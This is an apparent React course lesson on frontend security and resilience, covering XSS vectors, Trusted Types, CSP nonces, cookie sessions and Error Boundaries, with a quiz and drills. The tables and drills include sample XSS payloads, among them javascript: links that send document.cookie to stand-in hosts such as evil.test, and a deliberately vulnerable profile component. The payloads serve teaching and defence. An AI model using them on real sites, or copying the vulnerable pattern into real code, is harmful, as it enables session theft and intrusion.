@@ -1,0 +1,526 @@
+---
+title: "Security, Resilience & Error Architecture"
+description: "Production React security & reliability engineering: XSS threat modeling, JSX escaping gaps, W3C Trusted Types (React 19.3), CSP nonces & SRI, HttpOnly/SameSite CSRF defense, granular Error Boundaries, OpenTelemetry RUM observability, and progressive canary rollouts."
+sidebar:
+  label: "08 · Security & Resilience"
+  order: 8
+---
+
+import Quiz from '../../../../components/Quiz.astro';
+import Think from '../../../../components/Think.astro';
+import { Aside, Card, CardGrid, Tabs, TabItem } from '@astrojs/starlight/components';
+
+<Aside type="note" title="Prerequisites & Foundations">
+For server-boundary security (`server-only`, taint APIs, Server Function authorization), review [Lesson 03: RSC & Streaming SSR](../03-react-server-components-and-streaming-ssr/). For basic form validation and never trusting client prices, revisit [forms & checkout](../../intermediate/06-forms-checkout-and-validation/).
+</Aside>
+
+<Aside type="note" title="React Runtime Contract (5 Primitives Used Here)">
+- **JSX text escaping:** React escapes `{value}` text nodes only — *not* `href`/`src`, `<script>` JSON, object spreads, or `dangerouslySetInnerHTML`.
+- **Trusted Types (React 19.3):** Passes `TrustedHTML` objects directly to browser sinks without string coercion.
+- **Error Boundaries (class component):** Catch errors in Render, Lifecycles, and Constructors only (not event handlers or detached Promises).
+- **Streaming SSR `nonce`:** `renderToPipeableStream({ nonce })` stamps React's inline `<script>` tags to satisfy strict CSP.
+- **Hydration & SSR safety:** Server modules have no `window`/`document`; guard browser globals with `typeof window !== 'undefined'`.
+</Aside>
+
+<Aside type="tip" title="Plain-English Intuition First">
+Production security and reliability work like **three layers of transport safety**. **CSP nonces and Trusted Types** act like **airport security checkpoints**—even if a sneaky script tries to slip inside a bag (`innerHTML` or an unvalidated URL), the browser refuses to let anything through without an official stamped ticket. **Granular Error Boundaries** are **watertight ship bulkheads**: if a hull leak floods the "Recommended Articles" widget, sealing off that single compartment keeps the rest of the ship (like Checkout) floating smoothly. And **RUM + OpenTelemetry tracing** are **black-box flight recorders** telling you *which* route, bundle version, and backend trace actually failed for real passengers. Review **XSS / CSP / Trusted Types** in the [Glossary & Cheat Sheet](../../glossary/).
+</Aside>
+
+"React automatically prevents XSS" is one of the most dangerous myths in frontend engineering. React escapes *text nodes*—nothing more. A single unvalidated `href`, JSON-LD `<script>` tag, or `window.__INITIAL_STATE__` injection compromises every user session on your origin.
+
+---
+
+## XSS Threat Model: What JSX Escapes vs What It Doesn't
+
+| Vector | Safe by Default? | Attack Payload / Failure Mode | Fix |
+| :--- | :--- | :--- | :--- |
+| `{userInput}` in JSX text | **Yes** | `<img src=x onerror=alert(1)>` rendered as literal text | None needed |
+| `dangerouslySetInnerHTML` | **No** | Arbitrary HTML/script injection | Sanitize with **DOMPurify** + **Trusted Types** |
+| Dynamic `href` / `src` | **No** (React warns, still renders!) | `href="javascript:fetch('https://evil/'+document.cookie)"` | Allowlist `https:`, `http:`, `mailto:`, relative `/` via `new URL()` |
+| `<script>` JSON-LD / SSR state | **No** | `{"bio":"</script><script>alert(1)</script>"}` breaks out of `<script>`! | Escape `<` as `\u003c`, `>` as `\u003e`, `&` as `\u0026`, plus `\u2028`/`\u2029` |
+| Object-to-props spread (`{...untrustedJson}`) | **No** | Attacker supplies `dangerouslySetInnerHTML` key or `onClick`! | Explicitly destructure/pick allowed props; validate with Zod |
+| User-controlled CSS / SVG | **No** | Malicious `<svg>` with `<script>` or `onload`, or CSS exfiltration | Serve user SVGs via `<img>` from separate cookie-less domain / sanitize |
+
+```ts
+// Safe URL sanitizer for user-supplied links (SSR-safe + blocks protocol-relative //evil.com)
+export function sanitizeUrl(raw: string): string {
+  const trimmed = raw.trim();
+  if (trimmed.startsWith('//')) return '#'; // Blocks scheme-relative open redirect / phishing!
+  // Return same-page #hash / ?query links untouched so SSR never bakes in 'https://example.invalid'!
+  if (trimmed.startsWith('#') || trimmed.startsWith('?')) return trimmed;
+  try {
+    const base = typeof window !== 'undefined' ? window.location.origin : 'https://example.invalid';
+    const parsed = new URL(trimmed, base);
+    if (['https:', 'http:', 'mailto:'].includes(parsed.protocol)) {
+      if (trimmed.startsWith('/')) {
+        return parsed.origin === base ? parsed.pathname + parsed.search + parsed.hash : '#';
+      }
+      return parsed.toString();
+    }
+    return '#';
+  } catch {
+    return '#';
+  }
+}
+
+// Safe SSR state serialization (prevents </script> breakout XSS; guard undefined!)
+export function serializeForScript(data: unknown): string {
+  return JSON.stringify(data ?? null)
+    .replace(/</g, '\\u003c')
+    .replace(/>/g, '\\u003e')
+    .replace(/&/g, '\\u0026')
+    .replace(/\u2028/g, '\\u2028')
+    .replace(/\u2029/g, '\\u2029');
+}
+```
+
+---
+
+## W3C Trusted Types & React 19.3 Native Support
+
+Even with ESLint rules forbidding `dangerouslySetInnerHTML`, a single transitive npm dependency calling `el.innerHTML = str` can introduce DOM XSS. **Trusted Types** enforce DOM-XSS immunity **directly inside the browser engine** via a Content Security Policy header:
+
+```http
+Content-Security-Policy: require-trusted-types-for 'script'; trusted-types dompurify app-policy;
+```
+
+Once enforced, assigning a raw `string` to any dangerous sink (`innerHTML`, `outerHTML`, `eval`, `script.src`, `document.write`) **throws a `TypeError`**. Sinks only accept typed objects (`TrustedHTML`, `TrustedScriptURL`, `TrustedScript`) created by an audited policy.
+
+### What Changed in React 19.3
+
+Historically, passing a `TrustedHTML` object into `dangerouslySetInnerHTML={{ __html: trustedHtml }}` broke because React coerced it back to a plain string (`'' + obj`) before writing to the DOM. **React 19.3 adds first-class Trusted Types support in `react-dom`**, passing `TrustedHTML` / `TrustedScriptURL` objects straight through to browser sinks untouched!
+
+```tsx
+import { useMemo } from 'react';
+// For Node SSR, swap to `import DOMPurify from 'isomorphic-dompurify';` so sanitize() runs server-side too!
+import DOMPurify from 'dompurify';
+
+const POLICY_KEY = Symbol.for('app.dompurifyPolicy');
+function getHtmlPolicy(): TrustedTypePolicy | null {
+  if (typeof window === 'undefined' || !window.trustedTypes) return null;
+  const g = globalThis as Record<symbol, TrustedTypePolicy | undefined>;
+  if (g[POLICY_KEY]) return g[POLICY_KEY]!; // Survives Vite/Next HMR without throwing duplicate policy error!
+  try {
+    // RETURN_TRUSTED_TYPE: false tells DOMPurify to return a plain sanitized string
+    // because the browser's createPolicy wrapper itself constructs the TrustedHTML object.
+    const policy = window.trustedTypes.createPolicy('dompurify', {
+      createHTML: (dirty: string) => DOMPurify.sanitize(dirty, { RETURN_TRUSTED_TYPE: false }),
+    });
+    g[POLICY_KEY] = policy;
+    return policy;
+  } catch {
+    return null;
+  }
+}
+
+export function SafeRichArticle({ rawHtml }: { rawHtml: string }) {
+  // Memoize sanitization so unrelated parent re-renders don't re-parse large HTML strings!
+  // Note: for SSR, use `isomorphic-dompurify` or sanitize strictly inside a client-only path
+  // so SSR HTML string output and client TrustedHTML output never trigger a hydration mismatch!
+  const sanitized = useMemo(() => {
+    const policy = getHtmlPolicy();
+    if (policy) return policy.createHTML(rawHtml);
+    // Under enforced Trusted Types CSP, never fall back to a raw string — return empty safe markup if policy failed!
+    if (typeof window !== 'undefined' && window.trustedTypes) return '';
+    return DOMPurify.sanitize(rawHtml);
+  }, [rawHtml]);
+
+  // React 19.3 preserves the TrustedHTML instance without stringifying it!
+  // Cast is needed only because @types/react types __html as `string` (not `string | TrustedHTML`).
+  return <article dangerouslySetInnerHTML={{ __html: sanitized as unknown as string }} />;
+}
+```
+
+<Aside type="tip" title="Confused? Watch & Read in Detail">
+- **Video:** [Trusted Types Explained [With Live Coding Demo]](https://www.youtube.com/watch?v=IeKLIwJ2ZMY) (Andrew Hoffman) — Live demo of locking down DOM XSS sinks with Trusted Types policies.
+- **Article:** [Cross-site scripting (XSS) - Security | MDN](https://developer.mozilla.org/en-US/docs/Web/Security/Attacks/XSS) — Authoritative breakdown of reflected, stored, and DOM-based XSS.
+- **Article:** [Trusted Types API - Web APIs | MDN](https://developer.mozilla.org/en-US/docs/Web/API/Trusted_Types_API) — Browser API reference for enforcing safe sink values via CSP.
+- **Article:** [Prevent DOM-based cross-site scripting vulnerabilities with Trusted Types | web.dev](https://web.dev/articles/trusted-types) — Practical deployment guide with CSP rollout steps.
+</Aside>
+
+---
+
+## CSP Nonces & Subresource Integrity (SRI)
+
+A strong production **Content Security Policy** eliminates inline script execution even if an XSS bug slips through *(roll out first using **`Content-Security-Policy-Report-Only`** with a `report-to` endpoint so you catch missing nonces before enforcing hard blocks!)*:
+
+```http
+Content-Security-Policy:
+  default-src 'self';
+  script-src 'self' 'nonce-{cryptoRandomBase64}' 'strict-dynamic';
+  style-src 'self' 'nonce-{cryptoRandomBase64}';
+  style-src-attr 'unsafe-inline';
+  object-src 'none';
+  base-uri 'none';
+  frame-ancestors 'none';
+  upgrade-insecure-requests;
+  require-trusted-types-for 'script';
+```
+
+- **Per-request cryptographic nonce**: Generated uniquely on every SSR HTML response (never hardcoded!) and attached to every inline `<script nonce="...">` emitted by React's `renderToPipeableStream({ nonce })` and framework bootstrap tags. *(Caveat: static/ISR pages cached at a CDN cannot mint unique per-request nonces — use dynamic SSR/edge middleware injection or hash-based CSP `'sha256-...'` for static shells!)*
+- **`style-src-attr 'unsafe-inline'` nuance**: Keeps `<style>` tags locked down by nonce while still allowing React's inline `style={{ transform: 'translateY(...)' }}` attribute writes used by virtualizers and animations.
+- **`'strict-dynamic'`**: Trusts dynamically loaded lazy chunks imported by a nonce-verified entry script—removing brittle domain allowlists! *(CSP3 note: when `'strict-dynamic'` is present, browsers ignore `'self'` for scripts — every entry script must carry the nonce.)*
+- **Subresource Integrity (SRI)**: For any third-party CDN script or static asset, pin `integrity="sha384-..." crossorigin="anonymous"` so a compromised CDN cannot serve tampered JS.
+- **Clickjacking protection**: `frame-ancestors 'none'` replaces legacy `X-Frame-Options: DENY`.
+
+### Wiring Per-Request CSP Nonces in Node / Express SSR
+
+```ts
+import crypto from 'node:crypto';
+import { renderToPipeableStream } from 'react-dom/server';
+import type { Request, Response } from 'express';
+
+export function ssrWithCsp(req: Request, res: Response) {
+  // Generate a fresh 128-bit cryptographic nonce per HTTP response
+  const nonce = crypto.randomBytes(16).toString('base64');
+
+  // Never cache nonce-stamped HTML at a shared CDN (otherwise every user gets the same frozen nonce!)
+  res.setHeader('Cache-Control', 'private, no-store');
+  res.setHeader(
+    'Content-Security-Policy',
+    [
+      "default-src 'self'",
+      `script-src 'self' 'nonce-${nonce}' 'strict-dynamic'`,
+      `style-src 'self' 'nonce-${nonce}'`,
+      "style-src-attr 'unsafe-inline'",
+      "object-src 'none'",
+      "base-uri 'none'",
+      "form-action 'self'", // default-src does NOT cover form-action!
+      "frame-ancestors 'none'",
+      "require-trusted-types-for 'script'",
+      "trusted-types dompurify",
+    ].join('; ')
+  );
+
+  const { pipe } = renderToPipeableStream(<App url={req.url} nonce={nonce} />, {
+    nonce, // React attaches nonce to its internal Suspense streaming <script> tags!
+    bootstrapModules: ['/assets/client.js'],
+    onShellReady() {
+      res.setHeader('Content-Type', 'text/html; charset=utf-8');
+      pipe(res);
+    },
+    onShellError(err) { res.status(500).send('<!doctype html><p>Error</p>'); console.error(err); },
+    onError(err) { console.error(err); },
+  });
+}
+```
+
+### Handling Chunk-Load Failures Across Rolling Deploys
+
+```tsx
+export function isChunkLoadError(error: Error): boolean {
+  return (
+    error.name === 'ChunkLoadError' ||
+    /Loading chunk [\d]+ failed|Failed to fetch dynamically imported module/i.test(error.message)
+  );
+}
+
+export function ChunkFallback({ error, reset }: { error: Error; reset: () => void }) {
+  if (isChunkLoadError(error)) {
+    return (
+      <div role="alert">
+        <p>A newer version of this app was deployed. Reload to continue safely.</p>
+        <button type="button" onClick={() => window.location.reload()}>
+          Reload App
+        </button>
+      </div>
+    );
+  }
+  return (
+    <div role="alert">
+      <p>This section hit an unexpected error.</p>
+      <button type="button" onClick={reset}>Retry</button>
+    </div>
+  );
+}
+```
+
+---
+
+## Auth & Session Security: Cookies vs `localStorage`
+
+**Never store long-lived JWTs or refresh tokens in `localStorage` or `sessionStorage`.** Any XSS flaw (or malicious npm supply-chain script) reads `localStorage.getItem('token')` in one line and exfiltrates sessions permanently.
+
+| Defense Layer | Implementation | Protects Against |
+| :--- | :--- | :--- |
+| **`HttpOnly` cookie** | Set by server (`Set-Cookie`) | JS/XSS reading session cookie via `document.cookie` |
+| **`Secure` flag** | HTTPS-only transmission | Man-in-the-middle plaintext interception |
+| **`SameSite=Lax` (or `Strict`)** | Browser blocks cross-site POST cookies | Most **CSRF** attacks |
+| **CSRF Token / Origin Check** | Verify `Origin` / `Sec-Fetch-Site` header + double-submit token on state-changing mutations | Cross-origin form/fetch attacks on older clients & subdomains |
+| **Short-lived session + rotation** | Rotate refresh tokens on use, revoke token family on reuse | Stolen session replay |
+
+---
+
+## Granular Error Boundaries & Blast-Radius Isolation
+
+An uncaught render error without an Error Boundary **unmounts the entire React root**, showing users a blank white screen—even if the failure happened inside a non-critical "Recommended Articles" sidebar widget!
+
+```tsx
+import { Component, type ErrorInfo, type ReactNode } from 'react';
+
+interface Props {
+  name: string;
+  fallback: (props: { error: Error; reset: () => void }) => ReactNode;
+  resetKeys?: unknown[];
+  children: ReactNode;
+}
+
+interface State {
+  error: Error | null;
+}
+
+export class ResilienceBoundary extends Component<Props, State> {
+  state: State = { error: null };
+
+  static getDerivedStateFromError(error: Error): State {
+    return { error };
+  }
+
+  componentDidCatch(error: Error, info: ErrorInfo) {
+    // Report to Sentry / OpenTelemetry with boundary name & componentStack
+    reportError(error, { boundary: this.props.name, componentStack: info.componentStack });
+  }
+
+  componentDidUpdate(prevProps: Props) {
+    // Auto-reset boundary when route/entity ID changes (including length changes)!
+    const prevKeys = prevProps.resetKeys ?? [];
+    const nextKeys = this.props.resetKeys ?? [];
+    const keysChanged =
+      prevKeys.length !== nextKeys.length ||
+      prevKeys.some((val, idx) => !Object.is(val, nextKeys[idx]));
+
+    if (this.state.error && keysChanged) {
+      this.setState({ error: null });
+    }
+  }
+
+  reset = () => this.setState({ error: null });
+
+  render() {
+    if (this.state.error) {
+      return this.props.fallback({ error: this.state.error, reset: this.reset });
+    }
+    return this.props.children;
+  }
+}
+```
+
+### What Error Boundaries Do *NOT* Catch (and How to Handle Each)
+
+*(Why Error Boundaries are still class components:)* React only exposes `getDerivedStateFromError` and `componentDidCatch` on class components — there is no Hook equivalent yet, because Fiber's error-unwinding path attaches caught errors to the class instance's update queue. To escalate an async/event-handler error into a boundary, call `setFatalError(() => { throw err; })`, which re-throws inside the next Render pass where the nearest boundary catches it!
+
+Error Boundaries only catch errors thrown during **Render, Lifecycle methods, and Constructors**—they miss:
+1. **Event handlers** (`onClick` async failures): handle with `try/catch` + toast/inline state, or rethrow into state if you want the boundary to catch it.
+2. **Async `setTimeout` / Promises / WebSockets**: either handle directly, attach a global `window.addEventListener('unhandledrejection', (e) => reportError(e.reason))` safety net, or use **`throwOnError`** (TanStack Query), **React 19 `use(promise)`**, or trigger `setState(() => { throw err; })` to propagate intentionally to the nearest boundary.
+3. **Server-side rendering errors before streaming**: handled by `onShellError` / `onError` in `renderToPipeableStream`.
+4. **Chunk-load failures after a new deploy**: If User A holds an old tab and clicks a lazy route whose hashed chunk was purged from the CDN, `ChunkLoadError` fires! Detect it in your boundary, retry once with cache-busting, or show a friendly *"New version available — reload to update"* prompt (while keeping old chunks alive on CDN for 7+ days!).
+
+### Blast-Radius Tiering
+
+Wrap **independently** at 3 tiers:
+1. **App Root Boundary** — last-resort full-page recovery + "Reload App" button.
+2. **Route Boundary** — broken `/settings` page keeps top `<Navbar>` and navigation working!
+3. **Widget Boundary** — crashed live chat or analytics chart degrades gracefully to a local card with a "Retry" button; core checkout keeps working.
+
+<Aside type="tip" title="Confused? Watch & Read in Detail">
+- **Video:** [Learn React Error Boundaries In 7 Minutes](https://www.youtube.com/watch?v=_FuDMEgIy7I) (Web Dev Simplified) — Quick, clear implementation of fallback error boundaries.
+- **Video:** [Error Handling in React (Complete Tutorial)](https://www.youtube.com/watch?v=OQQAv8t3bfc) (Cosden Solutions) — Full error-handling architecture across async calls and render trees.
+- **Article:** [Component – React](https://react.dev/reference/react/Component) — Official Error Boundary lifecycle docs (`getDerivedStateFromError`, `componentDidCatch`).
+</Aside>
+
+---
+
+## Real-User Observability (RUM) & Progressive Canary Rollouts
+
+Unit tests can't reproduce flaky ISP packet loss, Safari iOS memory limits, or ad-blocker interference. Staff teams close the loop with **production observability**:
+
+- **Structured Error Tracking (Sentry / Datadog)**: Upload **hidden source maps** during CI (`hidden: true` so source code isn't publicly exposed on CDN!), attach `release` SHA, `boundary` name, `route`, and **React componentStack** (never log raw PII/request bodies!).
+- **OpenTelemetry Distributed Tracing**: Propagate `traceparent` HTTP headers from browser `fetch` spans into backend microservices so a slow React checkout button maps directly to the exact slow Postgres query!
+- **Web Vitals Attribution (`web-vitals/attribution`)**: Measure **p75/p95** LCP, INP, and CLS segmented by **route, device memory (`navigator.deviceMemory`), connection type, and JS bundle version**:
+  ```ts
+  import { onINP } from 'web-vitals/attribution';
+  onINP(({ value, attribution }) => sendTelemetry({ metric: 'INP', value, target: attribution.interactionTarget }));
+  // Fetch propagation: headers: { traceparent: `00-${traceId}-${spanId}-01` }
+  ```
+- **Safe Feature Flags & Canary Rollouts**:
+  - Ship risky rewrites behind flags with **kill switches** (instant rollback without waiting 20 min for CI deploy!).
+  - Ramp `1% internal → 5% canary → 25% → 100%`, monitoring automated **guardrail alerts** (JS error rate, checkout conversion, INP p95).
+  - Clean up dead flags every sprint—stale flags double combinatorial test complexity.
+
+---
+
+<Think id="mastery-08-think" prompt="Your app uses HttpOnly + Secure + SameSite=Lax cookies and React's default JSX escaping. Yesterday, a security audit flagged two critical issues: (1) a user profile page embeds SSR initial JSON inside a <script> tag with raw JSON.stringify(profile), and (2) an automated deploy purged old hashed JS chunks immediately on rollout. Explain the exact exploit/outage for each and the concrete fix.">
+1. **Raw `JSON.stringify` inside `<script>`**: If a user sets their display name to `</script><script>fetch('/api/admin/delete',{method:'POST'})</script>`, the HTML parser closes the `<script>` tag mid-JSON and **executes attacker JS on the victim's origin** (stored XSS). Because it executes *same-origin*, `HttpOnly` cookies don't stop authenticated `fetch` calls! **Fix**: escape `<`, `>`, `&`, `\u2028`, `\u2029` (or read from `<script type="application/json">` via `textContent` + `JSON.parse`) and enforce nonce-based CSP + Trusted Types.
+2. **Purging old hashed chunks immediately**: Users with open tabs from the previous deploy click a lazy route, request `Settings.a1b2c3.js`, and hit `404` → `ChunkLoadError` crash! **Fix**: retain immutable hashed assets on CDN for at least 7–30 days (overlapping deployments), plus handle `ChunkLoadError` in Error Boundaries with a controlled reload prompt.
+</Think>
+
+<Quiz
+  question="Why does React 19.3's native Trusted Types support matter for applications using dangerouslySetInnerHTML under strict CSP?"
+  options={[
+    "It automatically removes all <script> tags without needing DOMPurify",
+    "It passes TrustedHTML objects straight to browser DOM sinks without coercing them to plain strings, preventing browser TypeError violations under require-trusted-types-for 'script'",
+    "It encrypts inline HTML props inside React Flight payloads",
+    "It disables CSP headers during development builds"
+  ]}
+  answer={1}
+>
+When `require-trusted-types-for 'script'` is active, browsers reject raw strings assigned to `innerHTML`. Older React coerced `TrustedHTML` objects back to strings; **React 19.3 preserves the typed `TrustedHTML` object**, enabling strict browser-enforced DOM XSS protection.
+</Quiz>
+
+<Quiz
+  question="Which of the following errors is NOT caught automatically by a React Error Boundary?"
+  options={[
+    "An exception thrown inside a function component body during render",
+    "An error thrown inside useLayoutEffect",
+    "An unhandled rejection inside an async fetch triggered by a button's onClick handler",
+    "A synchronous error thrown inside a class component constructor"
+  ]}
+  answer={2}
+>
+Error Boundaries catch errors during **render, lifecycle methods, and constructors**—not inside event handlers or detached async callbacks. Handle `onClick` async errors explicitly via `try/catch`, or forward them into React state / a Suspense `use()` promise if you want a boundary to render the fallback.
+</Quiz>
+
+---
+
+## Hands-On Staff Practice Drill
+
+### Drill 1: Patch Three XSS & Session Bugs in a Profile Component
+
+A security penetration test flags this React component during a pre-launch audit:
+
+```tsx
+export function PublicProfile({ profile }: { profile: any }) {
+  // Auth token fetched from localStorage on edit click
+  const handleSave = () => {
+    fetch('/api/profile', {
+      method: 'POST',
+      headers: { Authorization: `Bearer ${localStorage.getItem('jwt')}` },
+      body: JSON.stringify(profile),
+    });
+  };
+
+  return (
+    <div {...profile.extraProps}>
+      <a href={profile.website}>Visit Website</a>
+      <button onClick={handleSave}>Save</button>
+    </div>
+  );
+}
+```
+
+**Your task:** Identify all **three** vulnerabilities (and craft one concrete exploit payload for each), then write the hardened version.
+
+<details>
+<summary>Hint</summary>
+
+Inspect every trust boundary: `{...profile.extraProps}`, `href={profile.website}`, and `localStorage.getItem('jwt')`.
+</details>
+
+<details>
+<summary>Model Solution</summary>
+
+**Three vulnerabilities & exploits:**
+1. **Arbitrary prop spread (`{...profile.extraProps}`):** Attacker saves `{ dangerouslySetInnerHTML: { __html: "<img src=x onerror=alert(1)>" } }` or an `onClick` handler into JSON props—instant XSS bypass!
+2. **Unvalidated dynamic `href` (`profile.website`):** Attacker sets `website = "javascript:fetch('https://evil.test/?c='+document.cookie)"`. React warns in dev, **still renders the link**, and clicking it executes JS!
+3. **JWT in `localStorage`:** Any XSS flaw (or malicious npm dependency) steals the long-lived token permanently in one line.
+
+**Hardened rewrite:**
+
+```tsx
+import { sanitizeUrl } from './security';
+
+const readCsrfMetaToken = () =>
+  document.querySelector('meta[name="csrf-token"]')?.getAttribute('content') ?? '';
+
+interface ProfileProps {
+  profile: {
+    website: string;
+    displayName: string;
+    ariaLabel?: string; // explicit allowlisted prop only!
+  };
+}
+
+export function PublicProfile({ profile }: ProfileProps) {
+  const safeWebsite = sanitizeUrl(profile.website);
+
+  const handleSave = async () => {
+    // Session sent automatically via HttpOnly + Secure + SameSite=Lax cookie!
+    // Server must ALSO verify Origin / Sec-Fetch-Site AND an anti-CSRF token
+    // because SameSite=Lax considers sibling subdomains (evil.app.com -> api.app.com) "same-site"!
+    await fetch('/api/profile', {
+      method: 'POST',
+      credentials: 'same-origin',
+      headers: {
+        'Content-Type': 'application/json',
+        'X-CSRF-Token': readCsrfMetaToken(),
+      },
+      body: JSON.stringify({ website: safeWebsite, displayName: profile.displayName }),
+    });
+  };
+
+  return (
+    <div aria-label={profile.ariaLabel}>
+      <a href={safeWebsite} rel="noopener noreferrer">
+        Visit Website
+      </a>
+      <button type="button" onClick={handleSave}>Save</button>
+    </div>
+  );
+}
+```
+</details>
+
+### Drill 2: Catch an Unhandled Async Failure Inside a Resilient Widget
+
+Your team wrapped `<ExportButton />` in `<ResilienceBoundary>`, yet when the `/api/export` call returns `500`, the boundary **never renders its fallback**—it fails silently in the console! Explain why and wire up proper user-facing recovery (plus distinguish when to use inline error state vs Error Boundary propagation).
+
+<details>
+<summary>Hint</summary>
+
+Check which React phases Error Boundaries actually catch—and compare `try/catch` inside `onClick` versus throwing during render.
+</details>
+
+<details>
+<summary>Model Solution</summary>
+
+Error Boundaries only catch errors thrown during **render, lifecycle methods, and constructors**—**never** inside event handlers (`onClick`) or detached async promises.
+
+**Preferred fix for button actions (inline error state + retry, keeping the rest of the card interactive):**
+
+```tsx
+export function ExportButton({ reportId }: { reportId: string }) {
+  const [error, setError] = useState<string | null>(null);
+
+  async function onExport() {
+    setError(null);
+    try {
+      const res = await fetch(`/api/export/${reportId}`, { method: 'POST' });
+      if (!res.ok) throw new Error(`Export failed (${res.status})`);
+    } catch (err) {
+      setError(err instanceof Error ? err.message : 'Export failed');
+      reportError(err, { action: 'exportReport', reportId });
+    }
+  }
+
+  return (
+    <div>
+      <button type="button" onClick={onExport}>Export CSV</button>
+      {error && <p role="alert">{error}</p>}
+    </div>
+  );
+}
+```
+
+Use an **Error Boundary** only when the whole widget is unrecoverable (e.g., broken render data, `ChunkLoadError`, or a Suspense `use()` promise rejection)—you can escalate from an event handler intentionally via `setFatalError(() => { throw err; })` if needed.
+</details>
+
+---
+
+## Primary Sources
+
+- [MDN: Trusted Types API](https://developer.mozilla.org/en-US/docs/Web/API/Trusted_Types_API)
+- [web.dev: Strict CSP & Nonces](https://web.dev/articles/strict-csp)
+- [OWASP Cross-Site Scripting Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html)
+- [React Docs: Catching rendering errors with an Error Boundary](https://react.dev/reference/react/Component#catching-rendering-errors-with-an-error-boundary)
+- [OpenTelemetry Browser Instrumentation](https://opentelemetry.io/docs/languages/js/getting-started/browser/)
+- Next: [09 · Large-Scale Architecture, Monorepos & Micro-Frontends →](../09-large-scale-architecture-monorepos-and-microfrontends/)
